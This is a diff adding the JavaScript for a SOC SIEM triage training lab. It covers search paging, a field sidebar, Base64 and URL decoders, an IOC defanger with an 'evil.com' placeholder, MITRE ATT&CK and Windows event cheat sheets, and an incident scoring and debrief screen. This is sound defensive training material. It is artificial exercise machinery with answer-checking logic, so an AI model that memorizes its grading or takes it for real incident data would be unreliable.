+function pager(p, n) { let h = `<button ${p === 0 ? 'disabled' : ''} onclick="goPage(${p - 1})">‹ Prev</button>`; for (let i = 0; i < n; i++) if (i < 2 || i >= n - 2 || Math.abs(i - p) <= 2) h += `<button class="${i === p ? 'on' : ''}" onclick="goPage(${i})">${i + 1}</button>`; else if (Math.abs(i - p) === 3) h += '<span>…</span>'; return h + `<button ${p >= n - 1 ? 'disabled' : ''} onclick="goPage(${p + 1})">Next ›</button>`; }
+function goPage(p) { SESS[CUR.id].page = p; renderResults(); $('#results').scrollIntoView({ block: 'start' }); }
+function hlRaw(raw) { return esc(raw).replace(/(^|\s)([\w.:\-]+)=(&quot;.*?&quot;|\S+)/g, '$1<span class="k">$2</span>=<span class="v">$3</span>'); }
+function evDetail(e) {
+  return `<table class="tbl small fd">${Object.keys(e).filter(k => k !== '_raw').map(k => { const v = k === '_time' ? fmtTime(e[k]) : e[k]; const js = JSON.stringify(String(v)).replace(/"/g, '&quot;'); return `<tr><th>${esc(k)}</th><td>${esc(v)}</td><td class="act">${k !== '_time' ? `<a title="Add to search" onclick="addTerm('${k}',${js})">＋</a> <a title="Exclude from search" onclick="addTerm('${k}',${js},true)">－</a>` : ''}</td></tr>`; }).join('')}</table>`;
+}
+function toggleEv(i) { const d = document.querySelector(`#ev${i} .evdetail`), c = document.querySelector(`#ev${i} .car`); const o = d.style.display === 'none'; d.style.display = o ? 'block' : 'none'; c.textContent = o ? '⌄' : '›'; }
+function fieldSidebar(rows) {
+  const counts = {}; rows.forEach(r => Object.keys(r).forEach(k => { if (k !== '_raw' && k !== '_time') { (counts[k] = counts[k] || new Map()); const v = String(r[k]); counts[k].set(v, (counts[k].get(v) || 0) + 1); } }));
+  const sel = ['host', 'index', 'sourcetype'];
+  const item = k => { const m = counts[k]; if (!m) return ''; const tot = [...m.values()].reduce((a, b) => a + b, 0); return `<div class="fld" onclick="fieldPop(this,'${esc(k)}')"><span class="fn">${esc(k)}</span><span class="fc">${m.size}</span></div>`; };
+  window._fcounts = counts; window._ftotal = rows.length;
+  return `<div class="fh">Selected Fields</div>${sel.map(item).join('')}<div class="fh">Interesting Fields</div>${Object.keys(counts).filter(k => !sel.includes(k)).sort((a, b) => a.localeCompare(b, undefined, { sensitivity: 'base' })).map(item).join('')}`;
+}
+function fieldPop(el, k) {
+  const old = document.querySelector('.fpop'); if (old) { const same = old.dataset.k === k; old.remove(); if (same) return; }
+  const m = window._fcounts[k], tot = window._ftotal; const top = [...m.entries()].sort((a, b) => b[1] - a[1]).slice(0, 10);
+  const pop = document.createElement('div'); pop.className = 'fpop'; pop.dataset.k = k;
+  pop.innerHTML = `<div class="fph"><b>${esc(k)}</b> <span class="muted">${m.size} values · top 10</span></div>
+    <div class="fpl"><a onclick="SESS[CUR.id].q+=' | top limit=20 ${esc(k)}';renderSearch();doSearch()">Top values</a> · <a onclick="SESS[CUR.id].q+=' | stats count by ${esc(k)}';renderSearch();doSearch()">Stats by</a></div>
+    ${top.map(([v, c]) => `<div class="fpv" onclick='addTerm(${JSON.stringify(k)},${JSON.stringify(v).replace(/'/g, "&#39;")})'><span>${esc(v.length > 60 ? v.slice(0, 60) + '…' : v)}</span><span>${c} <i>${(c / tot * 100).toFixed(1)}%</i></span></div>`).join('')}`;
+  el.after(pop);
+}
+function addTerm(k, v, neg) {
+  const ss = SESS[CUR.id]; const val = /[\s"|=]/.test(v) || v === '' ? '"' + String(v).replace(/"/g, '\\"') + '"' : v;
+  const t = (neg ? 'NOT ' : '') + k + '=' + val;
+  const parts = splitPipes(ss.q || ''); parts[0] = (parts[0] + ' ' + t).trim(); ss.q = parts.join(' | ');
+  renderSearch(); doSearch();
+}
+
+// ---------- Tools ----------
+function renderTools() {
+  $('#tabbody').innerHTML = `<div class="grid2">
+   <div class="panel"><h3>Base64 Decoder</h3><p class="muted">Auto-detects UTF-16LE (PowerShell -EncodedCommand) vs UTF-8.</p>
+    <textarea id="b64in" class="tin" placeholder="Paste Base64 here"></textarea><button class="btn" onclick="decB64()">Decode</button><pre id="b64out" class="tout"></pre></div>
+   <div class="panel"><h3>URL Decoder</h3><textarea id="urlin" class="tin" placeholder="Paste URL-encoded text"></textarea><button class="btn" onclick="decUrl()">Decode</button><pre id="urlout" class="tout"></pre>
+    <h3>Defang IOC</h3><input id="dfin" class="tin1" placeholder="http://evil.com/x or 1.2.3.4"><button class="btn" onclick="$('#dfout').textContent=$('#dfin').value.replace(/\\./g,'[.]').replace(/^http/i,'hxxp')">Defang</button><pre id="dfout" class="tout"></pre></div>
+   <div class="panel"><h3>MITRE ATT&CK Quick Reference</h3><table class="tbl small">
+    ${[['T1110.003', 'Password Spraying'], ['T1621', 'MFA Request Generation (fatigue)'], ['T1566', 'Phishing'], ['T1557', 'Adversary-in-the-Middle'], ['T1564.008', 'Email Hiding Rules'], ['T1071.001', 'C2 over Web Protocols'], ['T1547.001', 'Registry Run Keys'], ['T1567.002', 'Exfil to Cloud Storage'], ['T1560.001', 'Archive via Utility'], ['T1046', 'Network Service Discovery'], ['T1558.003', 'Kerberoasting'], ['T1105', 'Ingress Tool Transfer'], ['T1036.005', 'Masquerading: Match Legit Name/Location'], ['T1490', 'Inhibit System Recovery'], ['T1486', 'Data Encrypted for Impact'], ['T1098', 'Account Manipulation'], ['T1003.006', 'DCSync'], ['T1190', 'Exploit Public-Facing Application'], ['T0855 (ICS)', 'Unauthorized Command Message'], ['T0836 (ICS)', 'Modify Parameter'], ['T1568.002', 'Domain Generation Algorithms']].map(x => `<tr><th>${x[0]}</th><td>${x[1]}</td></tr>`).join('')}</table></div>
+   <div class="panel"><h3>Windows Event / Code Cheat Sheet</h3><table class="tbl small">
+    ${[['4624', 'Successful logon (Logon_Type 2=interactive, 3=network, 10=RDP)'], ['4625', 'Failed logon'], ['4720', 'User account created'], ['4722', 'User account enabled'], ['4728', 'Member added to security-enabled global group'], ['4662', 'Operation on AD object (DCSync GUIDs!)'], ['4769', 'Kerberos service ticket (TGS) requested. 0x17 = RC4, 0x12 = AES256'], ['4104', 'PowerShell script block logging'], ['Sysmon 1', 'Process create'], ['Sysmon 3', 'Network connection'], ['Sysmon 11', 'File create'], ['Sysmon 13', 'Registry value set'], ['Sysmon 22', 'DNS query'], ['Sysmon 23', 'File delete'], ['Modbus FC 3', 'Read Holding Registers'], ['Modbus FC 5/6', 'Write Single Coil / Register'], ['Modbus FC 15/16', 'Write Multiple Coils / Registers']].map(x => `<tr><th>${x[0]}</th><td>${x[1]}</td></tr>`).join('')}</table></div></div>`;
+}
+function decB64() { const s = $('#b64in').value.trim().replace(/\s/g, ''); try { const bin = atob(s); let out; const bytes = Uint8Array.from(bin, c => c.charCodeAt(0)); let zeros = 0; for (let i = 1; i < bytes.length; i += 2) if (bytes[i] === 0) zeros++; if (bytes.length > 3 && zeros / (bytes.length / 2) > 0.6) out = new TextDecoder('utf-16le').decode(bytes) + '\n\n[decoded as UTF-16LE]'; else out = new TextDecoder('utf-8').decode(bytes) + '\n\n[decoded as UTF-8]'; $('#b64out').textContent = out; } catch (e) { $('#b64out').textContent = 'Invalid Base64: ' + e.message; } }
+function decUrl() { try { $('#urlout').textContent = decodeURIComponent($('#urlin').value.replace(/\+/g, ' ')); } catch (e) { $('#urlout').textContent = 'Error: ' + e.message; } }
+
+// ---------- Notes ----------
+function renderNotes() {
+  $('#tabbody').innerHTML = `<div class="panel"><h3>Investigation Notes <span class="muted">(auto-saved, included in exported report)</span></h3>
+   <textarea id="notes" class="notes" placeholder="Timeline, IOCs, key findings, searches that worked...">${esc(ST.notes[CUR.id] || '')}</textarea></div>`;
+  $('#notes').addEventListener('input', e => { ST.notes[CUR.id] = e.target.value; save(); });
+}
+
+// ---------- Determination ----------
+function norm(v) { return String(v ?? '').trim().toLowerCase().replace(/^["']|["']$/g, '').replace(/\\+/g, '\\').replace(/\.$/, '').replace(/\s+/g, ' '); }
+function checkQ(q, a) {
+  if (q.type === 'mc') return Number(a) === q.answer;
+  if (q.type === 'num') { const n = parseFloat(String(a).replace(/[^\d.\-]/g, '')); return !isNaN(n) && n >= q.min && n <= q.max; }
+  return q.answers.map(norm).includes(norm(a));
+}
+function renderDetermination() {
+  const s = CUR, r = ST.results[s.id];
+  if (r) return renderDebrief();
+  $('#tabbody').innerHTML = `<div class="panel"><h3>1. Determination <span class="muted">(40 pts)</span></h3>
+   <div class="verdicts">${Object.entries(VERDICTS).map(([k, v]) => `<label class="vopt"><input type="radio" name="verdict" value="${k}"><b>${v}</b><span>${k === 'TP' ? 'Real malicious/unauthorized activity. Escalate.' : k === 'BTP' ? 'Real activity, but authorized/expected. Tune.' : 'Suspected behavior did not occur. Fix detection.'}</span></label>`).join('')}</div>
+   <h3>2. Investigation Questions <span class="muted">(60 pts)</span></h3>
+   ${s.questions.map((q, i) => `<div class="qq"><div class="qqt">${i + 1}. ${esc(q.q)}</div>${q.type === 'mc' ? q.options.map((o, j) => `<label class="mco"><input type="radio" name="q${i}" value="${j}"> ${esc(o)}</label>`).join('') : `<input class="tin1" id="q${i}" placeholder="${q.type === 'num' ? 'Enter a number' : 'Enter your answer'}" autocomplete="off">`}</div>`).join('')}
+   <h3>3. Analyst Summary</h3><textarea id="summary" class="tin" placeholder="Briefly describe what happened, the evidence, and your recommended response actions (min 30 characters)."></textarea>
+   <div class="submitrow"><button class="btn big" onclick="submitDet()">Submit & Close Incident</button><span class="muted">Hints used: ${ST.hints[s.id] || 0} (−${(ST.hints[s.id] || 0) * 5} pts)</span></div></div>`;
+}
+function submitDet() {
+  const s = CUR; const v = (document.querySelector('input[name=verdict]:checked') || {}).value;
+  if (!v) return alert('Select a determination.');
+  const answers = s.questions.map((q, i) => q.type === 'mc' ? (document.querySelector(`input[name=q${i}]:checked`) || {}).value : $('#q' + i).value);
+  if (answers.some(a => a === undefined || String(a).trim() === '')) return alert('Answer all investigation questions.');
+  const summary = $('#summary').value.trim(); if (summary.length < 30) return alert('Write an analyst summary (at least 30 characters).');
+  const per = 60 / s.questions.length; const correct = s.questions.map((q, i) => checkQ(q, answers[i]));
+  let score = (v === s.verdict ? 40 : 0) + correct.reduce((a, c) => a + (c ? per : 0), 0) - (ST.hints[s.id] || 0) * 5;
+  score = Math.max(0, Math.round(score));
+  ST.results[s.id] = { verdict: v, answers, correct, score, summary, hints: ST.hints[s.id] || 0, closed: new Date().toISOString() };
+  save(); TAB = 'determination'; renderAll();
+}
+function renderDebrief() {
+  const s = CUR, r = ST.results[s.id], ok = r.verdict === s.verdict;
+  $('#tabbody').innerHTML = `<div class="panel">
+   <div class="scorebox ${r.score >= 80 ? 'good' : r.score >= 50 ? 'ok' : 'bad'}"><div class="sbig">${r.score}<span>/100</span></div><div>Closed ${new Date(r.closed).toLocaleString()}<br>Hints used: ${r.hints}</div></div>
+   <h3>Determination</h3><p>${ok ? '✅' : '❌'} You chose <b>${VERDICTS[r.verdict]}</b>. ${ok ? 'Correct.' : `Correct answer: <b>${VERDICTS[s.verdict]}</b>.`}</p>
+   <h3>Investigation Questions</h3><table class="tbl small">${s.questions.map((q, i) => `<tr><td>${r.correct[i] ? '✅' : '❌'}</td><td>${esc(q.q)}<br><span class="muted">Your answer:</span> ${esc(q.type === 'mc' ? q.options[r.answers[i]] : r.answers[i])}${r.correct[i] ? '' : `<br><span class="ans">Expected: ${esc(q.type === 'mc' ? q.options[q.answer] : q.type === 'num' ? (q.min === q.max ? q.min : q.min + '–' + q.max) : q.answers[0])}</span>`}</td></tr>`).join('')}</table>
+   <h3>Instructor Debrief</h3><div class="debrief">${esc(s.debrief)}</div>
+   <h3>Solution Searches</h3>${s.hints.map(h => `<div class="hint">${esc(h)}</div>`).join('')}
+   <h3>Your Summary</h3><div class="debrief">${esc(r.summary)}</div>
+   <button class="btn ghost" onclick="reopen()">↺ Reset & retry this incident</button></div>`;
+}
+function reopen() { if (!confirm('Clear your result for this incident and try again? (Hint usage is also reset.)')) return; delete ST.results[CUR.id]; delete ST.hints[CUR.id]; ST.status[CUR.id] = 'In Progress'; save(); TAB = 'overview'; renderAll(); }
+
+// ---------- Misc ----------
+function toast(m) { const t = $('#toast'); t.textContent = m; t.classList.add('show'); setTimeout(() => t.classList.remove('show'), 1600); }
+function showGuide(o) { $('#guide').style.display = o ? 'flex' : 'none'; }
+function exportReport() {
+  const lines = [`NORTHWIND INDUSTRIES SOC - SIEM TRIAGE LAB REPORT`, `Analyst: ${ST.analyst || '(not set)'}`, `Generated: ${new Date().toLocaleString()}`, ''];
+  let tot = 0;
+  SCENARIOS.forEach(s => {
+    const r = ST.results[s.id]; lines.push(`=== ${s.id} | ${s.title} | ${s.severity}`);
+    if (!r) { lines.push(`Status: ${statusOf(s)} (not submitted)`, ''); return; }
+    tot += r.score;
+    lines.push(`Score: ${r.score}/100 | Verdict: ${VERDICTS[r.verdict]} (${r.verdict === s.verdict ? 'correct' : 'incorrect - expected ' + VERDICTS[s.verdict]}) | Hints: ${r.hints}`);
+    s.questions.forEach((q, i) => lines.push(`  [${r.correct[i] ? 'OK' : 'X '}] ${q.q} -> ${q.type === 'mc' ? q.options[r.answers[i]] : r.answers[i]}`));
+    lines.push(`Summary: ${r.summary}`); if (ST.notes[s.id]) lines.push(`Notes:\n${ST.notes[s.id].trim()}`); lines.push('');
+  });
+  lines.splice(3, 0, `Total: ${tot} / ${SCENARIOS.length * 100}  (${SCENARIOS.filter(s => ST.results[s.id]).length}/${SCENARIOS.length} incidents closed)`);
+  const b = new Blob([lines.join('\n')], { type: 'text/plain' }); const a = document.createElement('a'); a.href = URL.createObjectURL(b); a.download = `SIEM_Lab_Report_${(ST.analyst || 'analyst').replace(/\W+/g, '_')}.txt`; a.click();
+}
+function resetAll() { if (!confirm('Reset ALL progress, notes, and scores?')) return; localStorage.removeItem(STORE_KEY); ST = loadState(); CUR = null; renderAll(); }
+document.addEventListener('DOMContentLoaded', () => {
+  $('#analyst').addEventListener('input', e => { ST.analyst = e.target.value; save(); });
+  $('#qfilter').addEventListener('change', renderQueue);
+  document.addEventListener('keydown', e => { if (e.key === 'Escape') showGuide(false); });
+  renderAll();
+});
+
+</script>
+</body>
+</html>
